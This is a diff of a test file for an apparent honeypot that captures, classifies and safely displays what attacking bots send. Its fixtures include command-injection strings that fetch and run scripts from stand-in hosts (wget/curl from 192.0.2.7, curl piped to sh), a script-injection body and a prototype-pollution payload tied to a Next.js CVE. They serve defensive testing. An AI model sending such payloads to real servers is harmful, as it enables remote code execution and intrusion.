@@ -1,14 +1,17 @@
-// What bots send: that all of it is kept, that reading it is safe, and that the
-// cleaned copy, for whatever leaves the account, holds nobody's secret.
+// What bots send: that all of it is kept, but only in the box (box.test.mjs), and that
+// what is known of it anywhere else is safe to read and holds nobody's secret.
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { gzipSync } from "node:zlib";
 import { DatabaseSync } from "node:sqlite";
-import { withLabyrinth } from "../src/index.js";
-import { payloadOf, wholeOf } from "../src/cut.js";
-import { KINDS, kindIn } from "../src/attacks.js";
-import { CVES, WOULD, explain } from "../src/explain.js";
-import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayload, readPayloads, readSources, readNewer, mostSince, drawSources, shownSafely } from "../src/payloads.js";
+import { withLabyrinth } from "../../src/index.js";
+import { payloadOf, wholeOf } from "../../src/cut.js";
+import { KINDS, kindIn } from "../../src/attacks.js";
+import { CVES, WOULD, explain, told } from "../../src/explain.js";
+import { cleanCopy } from "../../src/copy.js";
+import { BOX } from "../../src/box.js";
+import { boxFor } from "./box-world.mjs";
+import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayloads, readSources, readNewer, mostSince, drawSources, shownSafely } from "../../src/payloads.js";
 
 function d1() {
   const db = new DatabaseSync(":memory:");
@@ -197,7 +200,7 @@ test("a hit carries the number of its payload, and one payload is one row", asyn
   assert.deepEqual(e.rows.map((r) => r.doubles[19]), [kept[0].id, kept[0].id, kept[0].id]);
   await visit(ask("/.env", { headers: { "cf-connecting-ip": "203.0.113.9" } }), e);
   assert.equal(e.rows[3].doubles[19], 0);
-  assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM requests").get().n, 1);
+  assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM payloads").get().n, 1);
 });
 
 test("what is sent to an attacked address is kept anywhere, to any address only on a made-up host", async () => {
@@ -206,8 +209,10 @@ test("what is sent to an attacked address is kept anywhere, to any address only 
   const made = env({ LABYRINTH_COMPANY_HOSTS: "shop.example" });
   for (const e of [real, made]) {
     forgetPayloads();
+    const box = await boxFor();
+    e.LABYRINTH_BOX = box.binding;
     await visit(post("/goform/x", body), e);
-    assert.match((await readPayloads(e))[0].text, /colour/);
+    assert.match((await box.raw())[0].text, /colour/);
   }
   // There an attack sent to any address is one, and anything else gets the site's own 404.
   assert.equal((await visit(post("/some/page", body), made)).status, 500);
@@ -220,16 +225,16 @@ test("what is sent to an attacked address is kept anywhere, to any address only 
 
 test("on a real site only what was trapped is read, and nothing the site answers itself", async () => {
   forgetPayloads();
-  const e = env();
+  const box = await boxFor();
+  const e = env({ LABYRINTH_BOX: box.binding });
   const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
   // Not what its own pages and webhooks send.
   await visit(attack({ origin: "https://shop.example", "sec-fetch-site": "same-origin" }), e);
   await visit(attack({ "stripe-signature": "t=1" }), e);
-  assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour/);
+  assert.ok((await box.raw()).every((row) => !row.text.includes("colour")));
   await visit(attack(), e);
-  const kept = JSON.stringify(await readPayloads(e));
-  assert.match(kept, /colour/);
-  assert.match(kept, /password=hunter2secret/);
+  assert.ok((await box.raw()).some((row) => row.text.includes("colour=1&password=hunter2secret")));
+  assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour|hunter2secret/);
   // An address that is no trap stays the site's own business.
   const before = (await readPayloads(e)).length;
   await visit(post("/some/page", "x=;wget http://192.0.2.7/other"), e);
@@ -262,10 +267,10 @@ test("the whole request is kept as it came, and what Cloudflare adds is not", as
   const next = await of("/login?next=/x", { whole: true, headers, body: "username=root&password=root" });
   assert.equal(next.kind, "pair");
   const again = await of("/login", { whole: true, body: "username=jane&password=other" });
-  assert.notEqual(again.id, made.id);
-  assert.equal(again.skeleton, made.skeleton);
+  assert.notEqual(again.same, made.same);
+  assert.equal(again.trick, made.trick);
   // The same from another address and with another cookie is the same.
-  assert.equal((await of("/login?next=/x", { whole: true, headers: { ...headers, cookie: "sid=2", "x-forwarded-for": "203.0.113.4" }, body: "username=jane&password=Tr0ub4dor" })).id, made.id);
+  assert.equal((await of("/login?next=/x", { whole: true, headers: { ...headers, cookie: "sid=2", "x-forwarded-for": "203.0.113.4" }, body: "username=jane&password=Tr0ub4dor" })).same, made.same);
   const chat = await of("/v1/chat/completions", { whole: true, family: "models", body: '{"model":"m","messages":[{"role":"user","content":"a question"}]}' });
   assert.equal(chat.kind, "model");
   assert.match(new TextDecoder().decode(chat.body), /a question/);
@@ -273,50 +278,53 @@ test("the whole request is kept as it came, and what Cloudflare adds is not", as
   assert.equal(await of("/.env", { whole: true, headers: { cookie: "a=b" } }), null, "a plain visit is in the log already");
 });
 
-test("a file is kept, and only ever leaves as a download without a type", async () => {
+test("a file is kept in the box, and outside it there is only what kind it is", async () => {
   forgetPayloads();
-  const e = env();
+  const box = await boxFor();
+  const e = env({ LABYRINTH_BOX: box.binding });
   const program = new Uint8Array(70000).fill(7);
   program.set([0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0, 0, 0, 0]);
   await visit(ask("/goform/x", { body: program, headers: { "content-length": "70000", "cf-connecting-ip": "203.0.113.9" } }), e);
   const [row] = await readPayloads(e);
-  assert.deepEqual([row.kind, row.file.is, row.got, row.length, row.bytes], ["upload", "a Linux program", 65536, 70000, null]);
-  assert.match(row.text, /\[a Linux program, 70,000 bytes\]$/);
-  const open = (query) => payloads(null, e, { base: "/lab", session: { email: "owner@example.com" }, url: new URL(`https://lab.example/lab/payloads${query}`) });
-  const file = await open(`?id=${row.id}&get=1`);
-  assert.equal((await file.arrayBuffer()).byteLength, 65536);
-  assert.deepEqual(["content-type", "x-content-type-options"].map((n) => file.headers.get(n)), ["application/octet-stream", "nosniff"]);
-  assert.match(file.headers.get("content-disposition"), /^attachment; filename="payload-\d+\.bin"$/);
-  assert.match(file.headers.get("content-security-policy"), /sandbox/);
-  // A long text has a page of its own, and is as harmless there.
-  await visit(post("/goform/x", `x=;wget http://192.0.2.7/a&y=<script>${"b".repeat(9000)}END`), e);
-  const long = (await readPayloads(e)).find((p) => p.kind === "command");
-  assert.match(long.text, /\[and 5,\d\d\d more bytes\]$/);
-  const html = await (await open(`?id=${long.id}`)).text();
-  assert.match(html, /&lt;script&gt;b+END/);
-  assert.match(html, /192\.0\.2\[\.\]7/);
-  for (const id of ["1", "x", "1e99"]) assert.equal((await open(`?id=${id}&get=1`)).status, 404, id);
+  assert.deepEqual([row.kind, row.file.is, row.length, row.fetches], ["upload", "a Linux program", 70000, []]);
+  assert.match(row.file.print, /^[0-9a-f]{64}$/);
+  const [whole] = await box.raw();
+  assert.deepEqual([whole.id, whole.body.length, whole.length], [row.id, 65536, 70000]);
+  assert.deepEqual(whole.body.subarray(0, 8), program.subarray(0, 8));
+  // The page has no way to hand out what was sent, whatever it is asked for.
+  const open = async (query) => (await payloads(null, e, { base: "/lab", session: { email: "owner@example.com", role: "owner" }, token: "t", url: new URL(`https://lab.example/lab/payloads${query}`) }));
+  for (const query of [`?id=${row.id}&get=1`, `?id=${row.id}`, "?id=1&get=1", ""]) {
+    const page = await open(query);
+    assert.match(page.headers.get("content-type"), /^text\/html/);
+    assert.equal(page.headers.get("content-disposition"), null);
+    const html = await page.text();
+    assert.doesNotMatch(html, /\x07|ELF/);
+    assert.match(html, /a Linux program, 70,000 bytes\. SHA-256/);
+  }
 });
 
 test("no end of password guesses never pushes out an attack, and too much is dropped, the oldest first", async () => {
   forgetPayloads();
-  const e = env();
-  const was = { ...PAYLOADS };
+  const box = await boxFor();
+  const e = env({ LABYRINTH_BOX: box.binding });
+  const [was, most] = [{ ...PAYLOADS }, { ...BOX }];
   const now = Date.UTC(2026, 11, 26, 3, 17);
   const keep = (path, body, at = now) => keepPayload(e, ask(path, { body }), { sent: { bytes: new TextEncoder().encode(body), length: body.length } }, at);
-  Object.assign(PAYLOADS, { perDay: [4, 4], perMinute: [1000, 1000] });
+  Object.assign(BOX, { perDay: [4, 4], perMinute: [1000, 1000] });
   try {
     for (let i = 0; i < 9; i++) await keep("/login", `username=admin&password=no${i}`, now - 5000 + i);
     for (let i = 0; i < 3; i++) await keep("/a", `x=;wget http://192.0.2.7/${i}${"z".repeat(3000)}`, now - 4000 + i);
     const kinds = (await readPayloads(e)).map((p) => p.kind);
     assert.deepEqual([kinds.filter((k) => k === "guess").length, kinds.filter((k) => k === "command").length], [4, 3]);
     const [group] = groupPayloads(await readPayloads(e), []).filter((g) => g.kind === "guess");
-    assert.equal(group.pairs.size, 4);
-    PAYLOADS.bytes = 14000;
+    assert.equal(group.tried.size, 4);
+    const sizes = e.LABYRINTH_DB.db.prepare("SELECT length(copy) + 150 AS n FROM payloads ORDER BY last DESC").all().map((r) => r.n);
+    PAYLOADS.bytes = sizes[0] + sizes[1];
     assert.equal(await dropOldPayloads(e, { now }), "5 old ones dropped");
     assert.deepEqual((await readPayloads(e)).map((p) => p.last), [now / 1000 - 4 + 0.002, now / 1000 - 4 + 0.001].map(Math.floor));
   } finally {
     Object.assign(PAYLOADS, was);
+    Object.assign(BOX, most);
   }
 });
 
@@ -327,7 +335,7 @@ test("a flood of different payloads ends at the day's most, and a database that 
   Object.assign(PAYLOADS, { perDay: [5, 5], perMinute: [1000, 1000] });
   try {
     for (let i = 0; i < 12; i++) assert.ok(await keepPayload(e, ask(`/a?x=;wget+http://192.0.2.7/${i}`), {}));
-    assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM requests").get().n, 5);
+    assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM payloads").get().n, 5);
   } finally {
     Object.assign(PAYLOADS, { perDay: day, perMinute: minute });
   }
@@ -345,22 +353,20 @@ test("a tool that sends hundreds of different attacks in a minute has all of the
   const e = env();
   const now = Date.UTC(2026, 11, 26, 9, 0);
   for (let i = 0; i < 250; i++) await keepPayload(e, ask(`/a?x=;wget+http://192.0.2.7/${i}`), {}, now + i * 200);
-  assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM requests").get().n, 250);
+  assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM payloads").get().n, 250);
 });
 
-test("a look for a hole is not called an attack, also where it was kept as one before", async () => {
+test("a look for a hole is not called an attack", async () => {
   forgetPayloads();
   const e = env();
-  const send = (body) => keepPayload(e, ask("/", { body, headers: { "next-action": "x" } }), { sent: { bytes: new TextEncoder().encode(body), length: body.length }, attack: true });
-  const id = await send("need=yes");
-  const told = (p) => explain({ kind: p.kind, text: p.core });
-  let p = await readPayload(e, id);
+  const send = async (body) => {
+    const id = await keepPayload(e, ask("/", { body, headers: { "next-action": "x" } }), { sent: { bytes: new TextEncoder().encode(body), length: body.length }, attack: true });
+    return (await readPayloads(e)).find((p) => p.id === id);
+  };
+  const p = await send("need=yes");
   assert.deepEqual([p.kind, told(p).cves, told(p).goes], ["test", ["CVE-2025-55182"], "React and Next.js servers"]);
   assert.equal(told(p).did, WOULD.test);
-  e.LABYRINTH_DB.db.exec("UPDATE requests SET kind = 'object'");
-  p = await readPayload(e, id);
-  assert.deepEqual([p.kind, told(p).did], ["test", WOULD.test]);
-  const real = await readPayload(e, await send('{"then":"$1:__proto__:then","_response":{"_prefix":"run()"}}'));
+  const real = await send('{"then":"$1:__proto__:then","_response":{"_prefix":"run()"}}');
   assert.deepEqual([real.kind, told(real).did], ["object", WOULD.command]);
 });
 
@@ -381,12 +387,15 @@ test("hostile text is shown as text, spelled out, and leads nowhere", async () =
   assert.match(safe, /hxxp:\/\/evil\[\.\]test\/x/);
   assert.match(safe, /192\.0\.2\[\.\]77/);
   assert.match(safe, /\\u202egnp\.exe\\x07/);
-  const row = { id: 5, skeleton: 6, first: 1, last: 2, kind: "script", text: nasty, core: nasty, got: 5000, length: 9000, bytes: null, file: null, pair: ["<b>a", ""], inner: { text: "<b>", how: ["<i>"], more: false }, fetches: [{ host: "evil.test", port: 0, path: "/<x>", role: "load" }] };
-  const html = drawPayloads(groupPayloads([row, { ...row, id: 7 }], [{ id: 5, ip: "203.0.113.9", n: 3, ms: 9000, last: 5 }, { id: 7, ip: "203.0.113.8", n: 1, ms: 0, last: 9 }]), { here: "/p", bot: "/bot" });
-  assert.doesNotMatch(html, /<script\b|<b>|<i>|<x>|http:\/\/evil|evil\.test|\u202e/i);
+  // On a host that is all made up the copy says the most, so there it can do the most harm.
+  const secrets = [{ in: "password", length: 3, mark: "abcdefghijkl", shown: "" }, { in: "key", length: 9, shown: "<img src=x>" }];
+  const copy = cleanCopy({ id: 5, skeleton: 6, same: 7, made: 1, sealed: 2, kind: "script", outcome: "script", method: "GET", host: "old.shop.example", path: nasty.slice(4), length: 9000, user: "<b>a", secrets, wants: "<i>", talk: { method: "<b>", name: "<i>", client: "<x>" }, fetches: [{ host: "evil.test", port: 0, path: "/<x>", role: "load" }], fields: ["<b>"], heads: ["<i>"], inner: ["<i>"] });
+  const row = { ...copy, first: 1, last: 2, was: 0, account: 0, said: null };
+  const html = drawPayloads(groupPayloads([row, { ...row, id: 7 }], [{ id: 5, ip: "203.0.113.9", n: 3, ms: 9000, last: 5 }, { id: 7, ip: "203.0.113.8", n: 1, ms: 0, last: 9 }]), { here: "/p", bot: "/bot", open: true, token: '"><b>' });
+  assert.doesNotMatch(html, /<script\b|<b>|<i>|<x>|<img|http:\/\/evil|evil\.test|\u202e/i);
   assert.match(html, /<dd>2 that differ only/);
-  assert.match(html, /&lt;b&gt;a \/ \(empty\)/);
-  assert.match(html, /\/p\?id=5">Show all of it.*\/p\?id=5&amp;get=1/s);
+  assert.match(html, /<code>&lt;b&gt;a<\/code> \/ <code>\(empty\)<\/code>/);
+  assert.match(html, /name="id" value="5"><button type="submit" class="quiet">Open the box/);
   assert.match(html, /bot\?ip=203\.0\.113\.9/);
   assert.match(drawPayloads([], {}), /Nothing yet/);
 });
@@ -413,7 +422,7 @@ test("every address malware is loaded from is listed once, and none can be opene
   const e = env();
   for (const [path, ip] of [["/a.php?x=;wget+http://192.0.2.7:81/bins/a.sh", 1], ["/b.php?y=;cd+/tmp;wget+http://192.0.2.7:81/bins/a.sh;sh+a.sh", 2], ["/a.php?x=;curl+http://files.bad.example/b", 3], ["/a.php?x=;id", 4]]) await visit(ask(path, { headers: { "cf-connecting-ip": `203.0.113.${ip}` } }), e);
   const sources = await readSources(e);
-  assert.deepEqual(sources.map((s) => [s.host, s.port, s.path, s.ids.length]).sort(), [["192.0.2.7", 81, "/bins/a.sh", 2], ["files.bad.example", 0, "/b", 1]]);
+  assert.deepEqual(sources.map((s) => [s.host, s.port, s.path, s.ids.length]).sort(), [["192.0.2[.]7", 81, "/bins/a.sh", 2], ["files.bad[.]example", 0, "/b", 1]]);
   const html = drawSources(sources, sources.flatMap((s) => s.ids.map((id, i) => ({ id, ip: `203.0.113.${i}`, n: 2, last: 5 }))));
   assert.match(html, /<code>192\.0\.2\[\.\]7:81\/bins\/a\.sh<\/code>/);
   assert.match(html, /files\.bad\[\.\]example/);
@@ -432,10 +441,10 @@ test("what one campaign sent, from its row on the Campaigns page", async () => {
   await visit(post("/goform/two", "y=;curl http://192.0.2.8/other | sh"), e);
   const kept = await readPayloads(e);
   const real = globalThis.fetch;
-  globalThis.fetch = async () => Response.json({ data: kept.map((p) => ({ id: p.id, ip: p.text.includes("mine") ? "203.0.113.9" : "203.0.113.200", n: 1, ms: 5, last: 9 })) });
+  globalThis.fetch = async () => Response.json({ data: kept.map((p) => ({ id: p.id, ip: p.path.includes("one") ? "203.0.113.9" : "203.0.113.200", n: 1, ms: 5, last: 9 })) });
   try {
     const open = async (query) => (await payloads(null, e, { base: "/lab", session: { email: "owner@example.com" }, url: new URL(`https://lab.example/lab/payloads${query}`) })).text();
-    const has = (html) => [/\/mine/.test(html), /\/other/.test(html)];
+    const has = (html) => [/goform\/one/.test(html), /goform\/two/.test(html)];
     assert.deepEqual(has(await open("")), [true, true]);
     const one = await open("?campaign=3");
     assert.deepEqual(has(one), [true, false]);
